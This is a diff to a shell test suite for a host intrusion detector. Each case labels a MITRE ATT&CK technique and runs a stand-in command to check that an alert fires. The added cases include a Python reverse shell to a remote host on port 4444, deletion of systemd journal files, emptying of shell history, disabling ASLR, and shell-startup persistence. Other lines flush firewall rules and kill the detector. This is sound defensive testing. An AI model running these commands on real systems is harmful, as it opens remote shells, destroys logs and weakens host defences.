@@ -144,6 +144,7 @@ try "job with at [T1053]" 'spool/at|spool/cron/at' "echo true | at now + 1 day"
 try "job at start (rc.local) [T1037.004]" 'rc.local' "root 'printf \"#!/bin/sh\ntrue\n\" >/etc/rc.local; chmod +x /etc/rc.local'"
 try "shell file: .bashrc [T1546.004]" '/.bashrc' "echo 'true # bench' >>~/.bashrc"
 try "shell file: .zshenv [T1546.004]" 'zshenv' "echo 'true # bench' >>~/.zshenv"
+try "shell file: who wrote it [T1546.004]" 'zlogin, written by /usr/bin/cp, under ' "echo 'true # bench' >~/work/zlogin && cp ~/work/zlogin ~/.zlogin"
 try "shell file: .bash_aliases [T1546.004]" 'bash_aliases' "echo 'alias sudo=\"sudo \"' >~/.bash_aliases"
 try "shell file: fish [T1546.004]" 'conf.d/bench.fish' "mkdir -p ~/.config/fish/conf.d && echo true >~/.config/fish/conf.d/bench.fish"
 try "shell file: for everyone [T1546.004]" 'profile.d/bench' "root 'echo true >/etc/profile.d/bench.sh'"
@@ -192,6 +193,9 @@ try "user added to the administrators [T1098.007]" 'benchuser was added to the g
 try "login settings for everyone [T1546.004]" 'etc/environment' "root 'echo BENCH=1 >>/etc/environment'"
 try "existing login rule changed (PAM) [T1556.003]" 'pam.d/(su|login|sshd)' "root 'f=/etc/pam.d/su; [ -e \$f ] || f=/usr/lib/pam.d/su; echo \"# bench\" >>\$f'"
 try "firewall rules thrown away [T1686]" 'firewall|Firewall' "sudo nft flush ruleset"
+try "kernel protection lowered [T1562.001]" 'randomize_va_space' "sudo sysctl -qw kernel.randomize_va_space=0"
+try "shell history emptied [T1070.003]" 'bash_history was emptied' "printf '%0300d\\n' 0 >~/.bash_history && sleep 12 && : >~/.bash_history"
+try "system log removed [T1070.002]" 'journal .*was emptied' "root 'rm -rf /var/log/journal/*/*.journal'"
 
 # --- Programs ---
 
@@ -209,6 +213,7 @@ try "program from no package calls out [T1071.001]" 'helper/agent' "mkdir -p ~/.
 try "program from no package after a linker ran [T1071.001]" 'dressed/agent' "mkdir -p ~/.local/share/dressed && ld --version && copy curl ~/.local/share/dressed/agent && ~/.local/share/dressed/agent -fsS http://$far:8000/ -o /dev/null; sleep 12"
 try "program from a temporary folder after a linker ran, calls out [T1071.001]" 'tmp/dressed' "ld --version && copy curl /tmp/dressed && /tmp/dressed -fsS http://$far:4444/ -o /dev/null; sleep 12"
 try "shell that talks to the internet itself [T1059]" 'bash, which has no business' "bash -c 'exec 3<>/dev/tcp/$far/4444; printf \"GET / HTTP/1.0\r\n\r\n\" >&3; cat <&3 >/dev/null'; sleep 12"
+try "shell run from another computer [T1059]" 'takes its commands from' "printf 'import socket, subprocess\\ns = socket.create_connection((\"$far\", 4444))\\nsubprocess.run([\"sh\"], stdin=s, stdout=s, timeout=10)\\n' >~/work/wire.py && python3 ~/work/wire.py; true"
 try "script that calls an address without a name [T1571]" 'reach[.]py|203[.]0[.]113[.]1:4444.*python' "printf 'import socket, time\ns = socket.create_connection((\"$far\", 4444))\ns.send(b\"GET / HTTP/1.0\\\\r\\\\n\\\\r\\\\n\")\ntime.sleep(12)\n' >~/work/reach.py && python3 ~/work/reach.py"
 try "shell that sends and is gone at once [T1059]" 'sh.*4444|4444' "bash -c '(exec 3<>/dev/tcp/$far/4444; echo x >&3) 2>/dev/null; true'"
 try "script that sends and is gone at once [T1059]" 'quick[.]py' "printf 'import socket\\nsocket.create_connection((\"$far\", 4444)).send(b\"x\")\\n' >~/work/quick.py && python3 ~/work/quick.py"
@@ -238,10 +243,10 @@ try "list of alerts emptied [T1685]" 'changed or emptied' ": >$guard/findings"
 settle 20
 try "alert taken out of the list [T1685]" 'changed or emptied' "sed -i 1d $guard/findings"
 settle 20
-try "guard stopped for a while [T1685]" 'was switched off for' "stop_guard && sleep 8 && start_guard"
-settle 20
+try "guard stopped for a while [T1685]" 'was switched off for' "stop_guard && sleep 12 && start_guard"
+settle 60
 try "guard killed [T1685]" 'ended without warning' "pkill -9 -x rasd-recorder; sleep 14; pgrep -x rasd-recorder || start_guard; true"
-settle 20
+settle 60
 if has_systemd; then
     try "kernel part switched off [T1685]" 'part in the kernel was switched off' "sudo systemctl stop rasd-setup@sam"
     settle 60
